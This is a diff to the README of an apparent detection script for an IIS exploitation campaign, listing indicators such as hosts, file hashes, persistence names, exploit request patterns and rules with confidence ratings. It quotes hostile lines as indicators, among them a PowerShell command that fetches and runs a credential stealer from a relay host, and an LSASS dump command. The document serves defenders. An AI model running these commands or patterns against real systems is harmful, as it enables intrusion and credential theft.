@@ -5,9 +5,9 @@ Random parts change on every host, so match on the fixed parts.
 
 Sources (links and how each was checked: [SOURCES.md](SOURCES.md)): **MS** = Microsoft MSRC,
 **FE** = Field Effect (updated 2026-12-11), **R7** = Rapid7 (2026-12-09, updated 2026-12-11), **H** = Huntress blog and
-IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** = Arctic Wolf,
+IOC CSV (2026-12-10), **A** = Acronis TRU (advisory and the "48 hours in" post, 2026-12-10), **K** = Kaseya (updated 2026-12-11), **AW** = Arctic Wolf,
 **TS** = TrustedSec, **SO** = Sophos X-Ops IoC CSV (2026-12-10), **BD** = Bitdefender IoC CSV (2026-12-10), **SR** = SOCRadar (staging-server write-up),
-**NA** = N-able MDR (first-hand, 2026-12-09, updated 2026-12-11), **MSB** = Microsoft Security blog on ARTEX (2026-12-11), **360** = Qihoo 360 antivirus team (WeChat, about 2026-12-11/12; third-party, not independently verified), **HL** = HoneyLabs honeypot report (first-hand; live timeline, last entry 2026-12-12 12:15 UTC), **HR** = Hudson Rock (an exposed operator workspace, 2026-12-12). FE also cites Sophos, Blackpoint Cyber and other researchers.
+**NA** = N-able MDR (first-hand, 2026-12-09, updated 2026-12-11), **MSB** = Microsoft Security blog on ARTEX (2026-12-11), **360** = Qihoo 360 antivirus team (WeChat, about 2026-12-11/12; third-party, not independently verified), **HL** = HoneyLabs honeypot report (first-hand; live timeline, last entry 2026-12-12 12:15 UTC), **HR** = Hudson Rock (an exposed operator workspace, 2026-12-12), **EL** = Elastic Security Labs (own telemetry, 2026-12-10), **LV** = Lupovis (an operator's exposed server and its sensors, 2026-12-11), **CY** = Cynet (telemetry and investigations, 2026-12-10, updated 2026-12-11). FE also cites Sophos, Blackpoint Cyber and other researchers.
 
 ## How indicators are classified
 
@@ -80,6 +80,18 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | 68.164.5[.]179 | IP | Target of 90 repeated connections from the Python implant in one case (role not stated: Moderate confidence) | NA |
 | proxy2.plexmex1bcd[.]tech | Domain | Host the embedded Python implant connects to | NA |
 | 43.163.227[.]71:443 | IP | HTTP POST beacon sending host details as JSON (already listed from Sophos) | NA, SO |
+| 186.240.199[.]73, 69.48.229[.]90:443 (`/main.exe`) | IP | Payload hosts in Elastic's post-exploitation telemetry | EL |
+| 149.104.111[.]81 (`/x`, `/x/<hex>`, `/nw2.exe`) | IP | Loader host (also in the Sophos CSV, without a telemetry note) | EL, K |
+| 179.43.140[.]215 | IP | Exploit source | A |
+| 172.245.80[.]44:443 | IP | C2 of the `nms` cloud-credential stealer | A |
+| 141.95.72[.]59:443, 15.235.234[.]199:443 | IP | Hosts of the `netsrv` miner cluster | A |
+| 38.76.210[.]37:4434 | IP | WDSEnum C2 | A |
+| greedycat.oss-cn-hongkong[.]aliyuncs[.]com | Domain | OSS bucket hosting the WDSEnum side-load. Block the bucket, not the provider | A |
+| relay.coral-86.eu[.]org, nemesis-relay.coral-86-2.workers[.]dev, nemesis-relay.infraestrutura-dab.workers[.]dev | Domain | Relays of the `nms` / `nc.ps1` stealer, which takes AWS IAM role and ECS credentials: `iex((iwr -usebasicparsing hxxps://relay.coral-86.eu[.]org/nc.ps1).content)` | A, K, SO |
+| openclowrestui[.]com | Domain | Operator panel (`/api/v2`, `POST /api/v2/generator/builds`) | LV |
+| localaiphotoshop[.]com, near-copper-alligator.myfilebase[.]com (an IPFS gateway host serving two payload CIDs) | Domain | Hosts in Elastic's indicator list (both also in the Sophos telemetry CSV) | EL, SO |
+| docushare.b-cdn[.]net (`/GetDocumentByName.php?path=abc.zip`) | Domain | CDN host serving an archive. Moderate: the name matches a commercial product | EL |
+| downlsrv[.]com | Domain | In Kaseya's 2026-12-11 update and the Sophos telemetry CSV. Moderate: Kaseya does not say whether it saw it itself | K, SO |
 
 N-able also lists public Ethereum RPC endpoints (`eth.drpc[.]org`, `rpc.flashbots[.]net`, `rpc.mevblocker[.]io`,
 `eth.merkle[.]io`) that the implant queries. They are real services, so they are not indicators here (N-able: "alert on
@@ -87,7 +99,8 @@ the source process, not the hostname").
 
 A match on an IP or domain is reported at **Moderate** confidence (`NEM-NET-001`): addresses change hands and hosting
 is shared, so one network match is a lead, not proof. A match only on the public file-sharing service `filebin[.]net`
-is Medium / Low.
+is Medium / Low. A host that an attacker made on a shared service (a `workers.dev` relay, an OSS bucket, an IPFS
+gateway host) is listed by its exact name and rated like any other host; the service's own domain is never listed.
 
 ## File hashes (SHA-256)
 
@@ -146,6 +159,28 @@ is Medium / Low.
 | a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636 | Listed in the Huntress CSV without a description | H |
 | 4f14d3ba90654680292653715e6ce5995b5f5cc7a66a9c7520b3be39ffe5c918 | `svhost.exe` loader | NA |
 | b4e7a8e32430b0b23844318ee88e34e5a7c2faa1cb632852d1fb4556fe3ae5c7 | Unpacked RAT (C2 endpoints `bots/register`, `bots/poll`, `bots/result`) | NA |
+| 42f6ad2519861fa5a4b95ec8bebc6f37c600c6f68acccb1410e0becf990603c7 | `zoom.exe` temporary file, the decrypted second stage | EL, A |
+| 874821f875cd379afcc8a041aeae03233b1ca38e70ce813f1695253ba9ba3235 | `agent.exe` / `logon32.exe` | EL |
+| d5046cdc58e9defb778d7c2eda85fcabf03d50dfd8f9cefb3b1f5b03fe1718ec | `D1.exe` | EL |
+| 359da271d6edf327c626a7048780f8eaa30f4df0564da5d905686b8b4afe4d64 | `D2.exe` | EL |
+| 69c51deecd92d7b1be6436d8fd81c49a6e6a6e4298210cf1dd13331647eb63b1 | `D3.exe` | EL |
+| 2f87b0754e7e7dae88e753e29a890d65f0c3edcb6fe688fc97fd8237afb71495 | `D4.exe` | EL |
+| d68da6f6700869d5bae41a9df9eb88ae2c6d58fa3ca57f527e7d3ee9e8f83bc8 | `C.exe` | EL |
+| 9f43186ff13c5ff299c1b52b7ba1bfb82f7a48c7cd9620c9d66a58b99a565363 | `S2.exe` | EL |
+| 10c58333f032cb49dc5762472184b66505cc975b1897056dd27f07eb2d294b2c | `ayalwt.dll` | LV |
+| f93c03e96ae19053fd74d169acc4785889d361942afb0dea11de94ae26872476 | `kjdaajlxp.dll` | LV |
+| 87c3415fb09ef45b154ec20a18abdb8a7ee1918ae83f0c9670f5040355bc6429 | `axfyti.dll` | LV |
+| 2ce7cee27db44244b8c782f6873eecf1027600c5862946ef93a8243f15abd527 | `npp.nzp`, the Notepad++ backdoor package in `C:\ProgramData\MSAgent` | LV |
+| 257d7f44fca6e5b99af399ad4640d3f6eabcbcd3313cafde6ea5bc5d4daf2d90 | `gp2.exe` | LV |
+| 78fad8d511290c6a6dfdb94d15e3d7e558b4eeaaf3ad373c4df2d9cb8ae3f9a5 | `ps2.exe` | LV |
+| c1a5c7c09fd05faa94973c9015c195a629c05c9525621826978274c9c210ad0c | `ps64j.exe` | LV |
+| d9fff802b2390e45d803a770a2264a0544945ada52fd0203ef5d55c4ef39a0bc | `agent.exe` of the WinHost crew (Go) | LV |
+| 54d64779b155cfc8a972ce4ffa35174e48790ada4f862a39aaef402e3b917009 | `winaie.msi` of the WinHost crew | LV |
+| f7ad94dd80c54168eb486024dd143143543c0e930e4d6789d37b49c3d4088579 | `avkiller_2d.zip` / `a.zip` | A |
+| 70845295fef0c8939d1e3ee5700558f5a941b4fb680a1b899063cb0a26904f64 | Dropped driver | A |
+| f83560719a0054cb9911811372d0fcb2d8b3704d30c5503cd0aeeccda3dc6b4b | Dropped driver | A |
+| d2fcf28897ddc2137141d838b734664ff7592e03fcd467a433a51cb4976b4fb1 | `wx.exe` miner in `C:\ProgramData\b` (rig ID `nz-%COMPUTERNAME%`) | A |
+| 27b17a1ebe7ce651ece0cb3a4992c8e696e0d83703613adb97f9b1446bd65768 | `grs.exe`, run as `grs.exe -cmd 'cmd /c whoami'` | CY |
 
 A hash match is reported as `ConfirmedArtifact` / High confidence (`NEM-HASH-001`): the file is a known malicious
 file. It does not show which vulnerability brought it there.
@@ -198,6 +233,13 @@ and not matched.
 | Files `o` and `e` in `%TEMP%` holding the labels `~~D~~` ... `~~END~~` | Output of the AD discovery command (only the labels are reported, never the content) | FE |
 | `sh.aspx` in a web root, especially an Office Web Apps web root, with `srv.exe` activity | Web-shell placement attempt (`NEM-ARTEX-003`; the names alone are common) | MSB |
 | `x64proc=` and `x64os=` in a new or changed web file, or in a compiled file in `Temporary ASP.NET Files` | Reply of a web shell placed under `/owa/auth` and `/Citrix/StoreWeb`. It also returns `identity=`, `domain=`, `user=`, `machine=`, `ver=`, `clr=` and `proc=w3wp:` (`NEM-SHELL-001`) | HR |
+| Scheduled tasks `WinHostUpdate`, `WinHostBoot`; Run value `WinHost` (pointing to `C:\ProgramData\WinHost\winhost.exe`); `C:\ProgramData\WinHost\agent.exe` | WinHost implant persistence | EL |
+| Scheduled task `WindowsTask` | Persistence. Medium: other software could use the name | EL |
+| Scheduled tasks `ZV7HqjIjz5`, `ZV7HqjIjz5Svc`; Run value `suFvKXWtWck` | Persistence | A |
+| Scheduled tasks `npp_<digits>` (at start-up) and `npp_<digits>m` (every 5 minutes), as SYSTEM | Notepad++ backdoor persistence | LV |
+| `C:\ProgramData\MSAgent\npp.nzp` (with `pl\npp_*\notepad++.exe`), `C:\tempXLINK\`, `C:\inetpub\temp\lsass.dmp` | Backdoor package, command-output folder, LSASS dump (`pd.exe -accepteula -ma`) | LV |
+| `nemesis_part_<NN>.txt`, `nemesis_collect.ps1`, `ps_7194d050.dat` in Temp | Files of the `nms` / `nc.ps1` stealer | A |
+| `settings_prod_*.aspx` (EL), `nxw3b.aspx` (CY), `inject_memshell.aspx` (K), `win_upd.aspx` (SO telemetry) in a web root | Web shells | EL, CY, K, SO |
 
 ## Command lines (children of w3wp.exe)
 
@@ -231,13 +273,20 @@ and not matched.
 | `cmd /c echo artex-7421` (framework name plus an intent number) | ARTEX execution marker | MSB |
 | `ARTEX-P5-` status strings | May come from ARTEX or imitate it (FE); not attribution | FE |
 | RAT owner GUID `63ea7e71-dffd-4f44-9e4f-198188f7e4ff`, header `X-Bot-Secret` | RAT command and control | NA |
+| `nemesis_part_`, `NEM_C2`, `nms-6f2a91c4`, `nemesis_collect`, `ps_7194d050` (run with `PsRun`) | Strings of the `nms` / `nc.ps1` cloud-credential stealer | A, K |
+| `NMSXMARK` (K), `__NEM_` (H), `__NO_WEBCONFIG__` (EL) | Tool markers | K, H, EL |
+| `ARTEX-FLEET-REUSE`, `-DL`, `-DLERR`, `-PROC`, `-NET`, `-ERR` | ARTEX-style status lines (`NEM-ARTEX-001`); Cynet calls the ARTEX link suspected | CY |
+| `WebConfigurationManager.GetSection("system.web/machineKey")` | Machine key read in PowerShell | H |
+| `set /a <4 digits>+<4 digits>` | Execution check. Info unless `w3wp.exe` started it: any batch file can add numbers | H |
+| `wmic process call create`, `([wmiclass]'Win32_Process').Create(`, `netsh winhttp show proxy`, `robocopy <share> NULL /L ... /BYTES`, `fsutil file createnew <file> 41943040` | Payload started through WMI (parent `WmiPrvSE.exe`, not `w3wp.exe`), proxy check, share sizing, a test file to time uploads. Medium, High from `w3wp.exe` | LV, EL |
 | Searches for HashiCorp Vault references and connection strings; access to `IPC`, `NETLOGON`, `SYSVOL` shares; local Azure Arc identity endpoint; PrintSpoofer, GodPotato | ARTEX post-exploitation (Microsoft gives no port or path for the Arc endpoint: the script matches the documented local endpoint `localhost:40342` and `IDENTITY_ENDPOINT`) | MSB |
 
 Harvest-type commands (config reads, secret searches, archiving, uploads, domain discovery, cloud metadata) are
 matched on every command on the host, so routine admin, backup and monitoring commands match them too. The script
 rates them High when `w3wp.exe` started the command and Medium otherwise. Machine-key, credential-dumping and
 potato privilege-escalation commands are always High. Domain discovery, domain share access, Vault searches and the
-Azure Arc endpoint are everyday administration when a person runs them: Info unless `w3wp.exe` started them.
+Azure Arc endpoint are everyday administration when a person runs them: Info unless `w3wp.exe` started them; so is
+the `set /a` execution check.
 Running `whoami` or `net user` is never on its own a sign of compromise.
 
 ## IIS logs
@@ -251,7 +300,8 @@ Running `whoami` or `net user` is never on its own a sign of compromise.
 | Headers `X-P` (a Base64 .NET assembly loaded with `Reflection.Assembly.Load`; about 50 requests over 35 WinSxS paths), `X-Cmd` (`CreateObject("WScript.Shell").Exec` of the header value), `X-Marker`, `X-NT` | Only visible as custom log fields (`NEM-HTTP-008`) | 360 |
 | Mostly HTTP 500 responses | 360 saw mostly 500 responses on a host that was compromised: a 500 does not mean the attempt failed. The script never lowers a finding because of the status | 360 |
 | User-Agents `nemesiis-go`, `nemesiis-go/1.0`, `nemesiis-cve-2026-142748-poc`, `nemesiis-9619`, `Sploitus.agency/1.0` | Exploit tools (`NEM-HTTP-007`; any `nemesis-` or `nemesiis-` name matches) | HL |
-| Headers `X-C` (command), `X-F` (file to read back), `X-S: k7d2x` (module trigger), `X-Implant-Token`, reply header `X-NemesIIS` | Only visible as custom log fields (`NEM-HTTP-008`). `X-Token` (a public exploit) is not matched: applications use that name for their own tokens | HL |
+| Headers `X-C` (command; Lupovis saw it too), `X-F` (file to read back), `X-S: k7d2x` (module trigger), `X-Implant-Token`, reply header `X-NemesIIS` | Only visible as custom log fields (`NEM-HTTP-008`). `X-Token` (a public exploit) is not matched: applications use that name for their own tokens | HL, LV |
+| User-Agent `iis-scan/1.0` | Scanner of the WinHost crew (`NEM-HTTP-007`, Info / Low) | LV |
 | `c=<command>` in the query, such as `c=whoami+>+%TEMP%nms659634.txt` | Command passed in parameter `c` (Medium) | HL |
 | `AppContextSwitches` / `_useLegacyPathHandling` in the URL | Payload that switches off legacy path handling from inside the worker process | HL |
 | `..%20/` and `..?\..\` path tricks; U+0085 or `%c2%85`, and `%u2028` / `%u201c` style forms | Exploit path variants. HTTP.sys rejects `%u` forms with a 400 before IIS logs them, so they show up in HTTPERR | HL |
@@ -259,7 +309,7 @@ Running `whoami` or `net user` is never on its own a sign of compromise.
 | `...` (three or more dots) path segments; stems of 250+ characters; very long runs of one character | Exploit requests | FE, H |
 | `Shared Sub New`, `HttpContext.Current.Response`, `Sub R(__ctrl` in the URL (spaces may appear as `+`) | VB source smuggled in the path | H |
 | `#If+P=0`, `#Const+P=1` in the URL (Medium; one vendor) | Both December 9 exploit sources Field Effect compared sent these with `Shared+Sub+New` and `Sub+R(__ctrl)` | FE (update 8) |
-| Requests to `w<8 hex>.aspx`, `_vti_<6 hex>.aspx`, `svc_<6>.aspx` | Web shell use | FE, H, K |
+| Requests to `w<8 hex>.aspx`, `_vti_<6 hex>.aspx`, `svc_<6>.aspx`, `settings_prod_*.aspx`, `nxw3b.aspx`, `inject_memshell.aspx`, `win_upd.aspx` | Web shell use | FE, H, K, EL, CY, SO |
 | Requests to `o_<6 chars>.txt` | Attacker reading command output back | FE, H |
 | `NemesIIS` in a user agent | Public PoC tools (attackers can change it) | TS |
 
@@ -284,8 +334,8 @@ report column.
 | NEM-HTTP-004 | Cookieless traversal | A cookieless-session element `(X(...))` **plus** encoded/repeated traversal or repeated separators | Medium / Moderate | Cookieless ASP.NET alone does not fire; traversal must be present too |
 | NEM-HTTP-005 | Suspicious ASP.NET target variation | >=3 of: WinSxS, an architecture token (`x86`/`amd64`/`wow64`), an ASP.NET target, repeated separators, or embedded VB source | Medium / Moderate | Requires three independent signals, to keep normal apps quiet |
 | NEM-HTTP-006 | Dynamic response-marker header | A `Response.AddHeader/AppendHeader/Headers` call **and** a custom `X-...` marker header of any value | Medium / Moderate | Matches the behaviour (setting a custom header), not the specific `X-Marker` / `X-NemesIIS` names seen in telemetry, so it is not defeated by renaming them |
-| NEM-HTTP-007 | Community-reported scanner User-Agent | The User-Agent names a NemesIIS tool: any `nemesis-` or `nemesiis-` name (`Nemesis-Killworld-Go`, `NemesIIS-Killworld-Go/1.0` (R7), `nemesiis-cve-2026-142748-weaponized`, `nemesiis-exec` (360), `nemesiis-go` (HL) and others) or `Sploitus.agency` (HL) | Info / Low | **Community-observed only.** User-Agents are trivially spoofed; this is context, never attribution. The benign Firefox/Chrome UAs reported alongside do not fire |
-| NEM-HTTP-008 | Exploit or implant header logged | The site logs `X-Cmd` (NA, 360), `X-P`, `X-Marker`, `X-NT` (360), `X-C`, `X-F`, `X-S`, `X-Implant-Token` or `X-NemesIIS` (HL) as a custom field (`X-Cmd`, `cs(X-Cmd)`, `sc(X-NT)` and so on) and a request carries a value. Standard IIS logs do not record request headers: the coverage table then says "Not configured", and no finding is not a clean result | High / Moderate | A site that uses its own header with one of these names |
+| NEM-HTTP-007 | Community-reported scanner User-Agent | The User-Agent names a NemesIIS tool: any `nemesis-` or `nemesiis-` name (`Nemesis-Killworld-Go`, `NemesIIS-Killworld-Go/1.0` (R7), `nemesiis-cve-2026-142748-weaponized`, `nemesiis-exec` (360), `nemesiis-go` (HL) and others) `Sploitus.agency` (HL) or `iis-scan/` (LV) | Info / Low | **Community-observed only.** User-Agents are trivially spoofed; this is context, never attribution. The benign Firefox/Chrome UAs reported alongside do not fire |
+| NEM-HTTP-008 | Exploit or implant header logged | The site logs `X-Cmd` (NA, 360), `X-P`, `X-Marker`, `X-NT` (360), `X-C` (HL, LV), `X-F`, `X-S`, `X-Implant-Token` or `X-NemesIIS` (HL) as a custom field (`X-Cmd`, `cs(X-Cmd)`, `sc(X-NT)` and so on) and a request carries a value. Standard IIS logs do not record request headers: the coverage table then says "Not configured", and no finding is not a clean result | High / Moderate | A site that uses its own header with one of these names |
 | NEM-CORR-001 | Related exploitation sequence | >=2 suspicious requests from one client IP within the correlation window (default 15 min, `-CorrelationMinutes`) | Medium, or High if the cluster contains a High request | Correlates by IP and time only; overlapping host-process telemetry is noted as timing overlap, not proof of causation. In-process execution can leave no child process |
 
 ### Host rules
@@ -293,7 +343,7 @@ report column.
 | Rule | Purpose | Fires when | Severity / Confidence | False-positive notes |
 |---|---|---|---|---|
 | NEM-AD-001 | AD discovery with section labels (FE update 9) | >=2 of the labels `~~D~~` ... `~~END~~` in a command line (4688, Sysmon), a script block (4104) or an `o` / `e` output file; or one label next to a discovery command | 2+ labels: High, High confidence under `w3wp.exe`, Moderate otherwise. One label: Medium | FE: the labels do not appear in normal admin commands. Plain discovery commands without labels are only harvest context |
-| NEM-ARTEX-001 | ARTEX-style execution marker | `artex-<2-6 digits>` or `ARTEX-P5-` in a command line or script block; also flags a service, task, Run value or running process that carries it | High; High confidence under `w3wp.exe` | Not attribution: the marker can be imitated. The word ARTEX on its own is not matched |
+| NEM-ARTEX-001 | ARTEX-style execution marker | `artex-<2-6 digits>`, `ARTEX-P5-` or `ARTEX-FLEET-` (CY) in a command line or script block; also flags a service, task, Run value or running process that carries it | High; High confidence under `w3wp.exe` | Not attribution: the marker can be imitated. The word ARTEX on its own is not matched |
 | NEM-ARTEX-002 | Compile-and-execute chain | `w3wp.exe` starts `vbc.exe`, and within 120 s the same `w3wp.exe` (by parent PID) or the compiler starts a shell or recon tool; an `App_Web_*.dll` written near that time is reported as observed, not observed, or not observable | High / Moderate (links inferred from PID and time) | The generic CVE-2026-142748 footprint (MSB); a compile alone is normal and does not fire |
 | NEM-ARTEX-003 | Web-shell placement | `sh.aspx` in a web root, rated by how many agree: new in the window, Office Web Apps web root, `srv.exe` (or a command naming `sh.aspx`) seen | Medium / Low (none) to High / High (all three) | Both names are common |
 | NEM-ARTEX-004 | Post-exploitation reconnaissance | Vault references, `IPC` / `NETLOGON` / `SYSVOL` share access, the local Azure Arc identity endpoint, potato tools (any `*potato*.exe`, HL) (harvest categories) | High from `w3wp.exe`; potato tools always High; the rest Info otherwise | Everyday admin work when a person runs it |
@@ -301,7 +351,7 @@ report column.
 | NEM-RAT-001 | RAT command and control (NA) | The owner GUID (High confidence) or `X-Bot-Secret` (Moderate) in a command line or script block; also flags a service, task, Run value or running process that carries them | High | `bots/register` alone is not matched (common path) |
 | NEM-HASH-001 | Known malicious file | SHA-256 matches a listed hash | High / High, `ConfirmedArtifact` | Confirms the file, not the vulnerability used |
 | NEM-NET-001 | Network indicator | Connection, DNS, hosts file or firewall log entry for a listed IP or domain | High / Moderate; `filebin.net`, `files.catbox.moe` or a scanner IP on a shared range (360, HL) alone: Medium / Low | Addresses change hands |
-| NEM-PERSIST-001 | Run-key indicator name | Run value `WinComponent` or `WinHealthMonitor` | High / Moderate | Name only |
+| NEM-PERSIST-001 | Run-key indicator name | Run value `WinComponent`, `WinHealthMonitor`, `WinHost` (EL) or `suFvKXWtWck` (A) | High / Moderate | Name only |
 | NEM-RANSOM-001 | Weaxor ransomware artefacts (360) | `svchost.<random>.exe` in System32 or SysWOW64; files ending `.wxx` in Temp folders or web roots | Fake svchost: High / Moderate (its hash is checked too); `.wxx`: High / High | Windows never uses a dotted `svchost` name; `.wxx` is only looked for where the script already walks |
 | NEM-RANSOM-002 | Ransomware preparation (360) | Shadow copy or backup deletion; database service stop, log clearing, Defender switched off or the High performance power plan (harvest categories) | Deletion: High from any parent; tampering: High from `w3wp.exe`, Medium otherwise | Admins stop SQL Server and clear logs during maintenance |
 | NEM-RANSOM-003 | Logs cleared, protection off (360) | System 104 / Security 1102 (a log was cleared), Defender 5001 / 5010 / 5012 (protection switched off) | Medium; High when two or more different logs are cleared within 10 minutes | Admins clear a log now and then |
